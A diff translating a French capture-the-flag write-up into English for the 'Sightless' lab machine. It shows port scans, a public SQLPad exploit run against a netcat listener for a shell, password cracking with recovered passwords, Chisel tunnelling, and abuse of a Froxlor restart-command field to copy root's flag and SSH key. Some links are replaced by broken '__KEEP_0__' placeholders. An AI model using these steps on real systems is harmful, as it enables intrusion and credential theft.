@@ -36,21 +36,21 @@ layout:
 
 ## Reconnaissance: <a href="#reconnaissance" id="reconnaissance"></a>
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (1359).png" alt=""><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (1360).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.11.32 -oG allPorts
@@ -58,15 +58,15 @@ nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.11.32 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (1361).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Scanning open ports with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (21,22,80)
+Using the extractPorts function to synthetically display open ports and copy them to the clipboard (21,22,80)
 
 <figure><img src="../../../.gitbook/assets/image (1362).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap:
+Port version scan with Nmap:
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p80,22,21 10.10.11.32 -oN targeted
@@ -74,7 +74,7 @@ nmap -sCV -p80,22,21 10.10.11.32 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (1365).png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP:
+To resolve domain names into IP addresses via DNS, we insert the domain name associated with its IP address into the `/etc/hosts` file:
 
 <figure><img src="../../../.gitbook/assets/image (1369).png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -87,7 +87,7 @@ On trouve un mail potentiel "`sales@sightless.htb`"
 ## Vulnerability SQLPad:
 
 {% hint style="info" %}
-**SQLPad** est un outil open-source qui permet d'exécuter, de visualiser et de partager Easyment des requêtes SQL via une interface web conviviale. Il est idéal pour les équipes de données ou les développeurs.
+**SQLPad** is an open-source tool that makes it easy to execute, view and share SQL queries via a user-friendly web interface. It is ideal for data teams or developers.
 {% endhint %}
 
 <figure><img src="../../../.gitbook/assets/image (1368).png" alt="" width="563"><figcaption></figcaption></figure>
@@ -96,9 +96,9 @@ On trouve un mail potentiel "`sales@sightless.htb`"
 
 <figure><img src="../../../.gitbook/assets/image (1370).png" alt=""><figcaption></figcaption></figure>
 
-**Version vulnérable:**
+**Vulnerable version:**
 
-L'instance à l'adresse [http://sqlpad.sightless.htb](http://sqlpad.sightless.htb) utilise la version 6.10.0, qui présente une vulnérabilité connue.
+The instance at [__KEEP_0__](__KEEP_1__) uses version 6.10.0, which has a known vulnerability.
 
 <figure><img src="../../../.gitbook/assets/image (1371).png" alt=""><figcaption></figcaption></figure>
 
@@ -111,37 +111,37 @@ git clone https://github.com/0xRoqeeb/sqlpad-rce-exploit-CVE-2022-0944
 cd sqlpad-rce-exploit-CVE-2022-0944
 ```
 
-**Exécution de l'exploit:**
+**Running the exploit:**
 
 ```bash
 python3 exploit.py http://sqlpad.sightless.htb/ 10.10.14.89 443
 ```
 
-Nous restons à l'écoute sur le port 443 avec `nc`, et obtenons un accès.
+We listen on port 443 with `nc`, and gain access.
 
 <figure><img src="../../../.gitbook/assets/image (1372).png" alt=""><figcaption></figcaption></figure>
 
 ## Privilege Escalation: <a href="#elevation-de-privileges" id="elevation-de-privileges"></a>
 
-En accédant à la racine du système, nous trouvons deux utilisateurs : `michael` et `node`, ainsi qu'un script nommé `linpeas.sh`. Ce dernier sert à faire une énumération du système pour détecter des vulnérabilités potentielles.
+Accessing the system root, we find two users: `michael` and `node`, as well as a script named `linpeas.sh`. The latter is used to enumerate the system to detect potential vulnerabilities.
 
 <figure><img src="../../../.gitbook/assets/image (1373).png" alt=""><figcaption></figcaption></figure>
 
-### **Énumération du Système (**[**LINpeas**](https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS)**):** <a href="#enumeration-du-systeme-linpeas" id="enumeration-du-systeme-linpeas"></a>
+### **System Enumeration (**[**LINpeas**](__KEEP_0__)**):** <a href="#enumeration-du-systeme-linpeas" id="enumeration-du-systeme-linpeas"></a>
 
 <figure><img src="../../../.gitbook/assets/image (1375).png" alt=""><figcaption></figcaption></figure>
 
-Nous utilisons Linpeas pour la reconnaissance des privilèges et découvrons les mots de passe hachés des utilisateurs `root` et `michael`.
+We use Linpeas for privilege recognition and discover the hashed passwords of users `root` and `michael`.
 
 <figure><img src="../../../.gitbook/assets/image (1374).png" alt=""><figcaption></figcaption></figure>
 
-Nous tentons de casser ces mots de passe avec John et le dictionnaire Rockyou :
+We try to crack these passwords with John and the Rockyou dictionary:
 
 ```bash
 john --wordlist=/usr/share/wordlists/rockyou.txt hash
 ```
 
-Voici les mots de passe récupérés :
+Here are the recovered passwords:
 
 `root:blindside`
 
@@ -151,27 +151,27 @@ Voici les mots de passe récupérés :
 
 ### Flag user.txt
 
-En nous connectant avec l'utilisateur `michael`, nous obtenons le fichier `user.txt`. Cependant, le mot de passe root semble incorrect.
+By logging in with user `michael`, we obtain the file `user.txt`. However, the root password seems incorrect.
 
 <figure><img src="../../../.gitbook/assets/image (1377).png" alt=""><figcaption></figcaption></figure>
 
 ### **Chisel (redirection de port)**
 
-Nous allons d'abord observer les ports ouverts en interne avec la commande suivante :
+We will first observe the open ports internally with the following command:
 
 ```bash
 netstat -nltp
 ```
 
-Nous remarquons que le port **8080** attire notre attention.
+We notice that the port **8080** catches our attention.
 
 <figure><img src="../../../.gitbook/assets/image (2280).png" alt=""><figcaption></figcaption></figure>
 
-En faisant une requête `curl` sur ce port, nous obtenons une page HTML contenant un formulaire de login avec un nom d'utilisateur et un mot de passe.
+By making a `curl` request on this port, we obtain an HTML page containing a login form with a username and password.
 
 <figure><img src="../../../.gitbook/assets/image (2281).png" alt=""><figcaption></figcaption></figure>
 
-Pour exposer ce contenu interne vers l'extérieur, nous allons utiliser l'outil **Chisel**. Nous allons transférer le binaire Chisel vers notre machine en utilisant **Python** et **wget** :
+To expose this internal content to the outside, we will use the **Chisel** tool. We will transfer the Chisel binary to our machine using **Python** and **wget**:
 
 ```bash
 wget http://10.10.15.35:321/chisel
@@ -181,41 +181,41 @@ python3 -m http.server 321
 
 <figure><img src="../../../.gitbook/assets/image (2282).png" alt=""><figcaption></figcaption></figure>
 
-Ensuite, nous mettons en écoute notre machine attaquante sur le port **8888** :
+Next, we listen to our attacking machine on port **8888**:
 
 ```bash
 chisel server -p 8888 -reverse
 ```
 
-Sur la machine cible, nous exécutons le script Chisel en mode client pour se connecter à notre machine attaquante sur le port **8888**. Nous redirigeons ainsi le localhost du port **8080** de la victime vers notre port **8081** :
+On the target machine, we run the Chisel script in client mode to connect to our attacking machine on port **8888**. We thus redirect the localhost of the victim's port **8080** to our port **8081**:
 
 <figure><img src="../../../.gitbook/assets/image (2283).png" alt=""><figcaption></figcaption></figure>
 
-De cette façon, nous avons exposé en externe le service qui tournait en interne sur le port **8080** (**Froxlor**).
+In this way, we externally exposed the service that was running internally on port **8080** (**Froxlor**).
 
 <figure><img src="../../../.gitbook/assets/image (2284).png" alt="" width="563"><figcaption></figcaption></figure>
 
 `admin:ForlorfroxAdmin`
 
 {% hint style="info" %}
-Froxlor est un panneau de contrôle de gestion d'hébergement web qui permet aux utilisateurs de gérer Easyment leurs serveurs et leurs services d'hébergement. Il fournit une interface conviviale pour la configuration et l'administration des ressources serveur, telles que les domaines, les bases de données, les comptes FTP, et les services de messagerie.
+Froxlor is a web hosting management control panel that allows users to easily manage their servers and hosting services. It provides a user-friendly interface for configuring and administering server resources, such as domains, databases, FTP accounts, and email services.
 {% endhint %}
 
 **Creation new PHP version :**
 
-Après vous être connecté, accédez à la section « PHP », puis à « Versions PHP-FPM » et créez une nouvelle version. Dans le champ de commande de redémarrage de PHP-FPM, saisissez la commande suivante : `cp /root/root.txt /tmp/root.txt`
+After logging in, go to the “PHP” section, then “PHP-FPM Versions” and create a new version. In the PHP-FPM restart command field, enter the following command: `cp /root/root.txt /tmp/root.txt`
 
 <figure><img src="../../../.gitbook/assets/image (1352).png" alt=""><figcaption></figcaption></figure>
 
-Enregistrez la configuration puis allez dans `http://127.0.0.1:8081/admin_settings.php?start=phpfpm`. Désactivez PHP-FPM et enregistrez les modifications, puis réactivez-le et enregistrez à nouveau. Cela déclenchera l'exécution de la commande de copie.
+Save the configuration then go to `http://127.0.0.1:8081/admin_settings.php?start=phpfpm`. Disable PHP-FPM and save the changes, then re-enable it and save again. This will trigger the copy command to execute.
 
 <figure><img src="../../../.gitbook/assets/image (1350).png" alt=""><figcaption></figcaption></figure>
 
-Voilà le fichier, il faut maintenant donner les droits :
+Here is the file, you must now give the rights:
 
 <figure><img src="../../../.gitbook/assets/image (1353).png" alt=""><figcaption></figcaption></figure>
 
-Pour procéder, répétez le même processus mais remplacez la commande par :
+To proceed, repeat the same process but replace the command with:
 
 ```bash
 chmod 644 /tmp/root.txt
@@ -225,7 +225,7 @@ chmod 644 /tmp/root.txt
 
 <figure><img src="../../../.gitbook/assets/image (1356).png" alt=""><figcaption></figcaption></figure>
 
-Pour se connecter, il faut juste copier la clé `id_rsa` (SSH de root) et refaire la procédure pour redonner les permissions:
+To connect, you just have to copy the `id_rsa` key (SSH from root) and repeat the procedure to restore the permissions:
 
 ```bash
 cp /root/.ssh/id_rsa /tmp/id_rsa
@@ -237,7 +237,7 @@ chmod 644 /tmp/root.txt
 
 <figure><img src="../../../.gitbook/assets/image (1357).png" alt=""><figcaption></figcaption></figure>
 
-Ensuite, connectez-vous avec la clé par SSH :
+Then log in with the key via SSH:
 
 ```bash
 ssh -i id_rsa root@localhost
